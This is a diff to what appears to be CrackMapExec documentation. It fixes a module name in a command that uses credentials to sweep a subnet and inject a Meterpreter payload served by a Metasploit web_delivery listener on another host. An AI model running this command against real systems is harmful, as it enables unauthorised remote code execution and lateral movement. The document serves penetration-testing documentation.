@@ -102,7 +102,7 @@ msf exploit(web_delivery) > run -j
 
 - Then just run the ```met_inject``` module and specify the LHOST and LPORT values:
 ```
-#~ crackmapexec 192.168.10.0/24 -u username -p password -M metinject -o SRVHOST=192.168.10.3 SRVPORT=8443 RAND=eYEssEwv2D SSL=http
+#~ crackmapexec 192.168.10.0/24 -u username -p password -M met_inject -o SRVHOST=192.168.10.3 SRVPORT=8443 RAND=eYEssEwv2D SSL=http
 ```
 
 ![image](https://user-images.githubusercontent.com/5891788/80824508-dcb3e880-8bde-11ea-8b5c-5fd2cdbd7413.png)
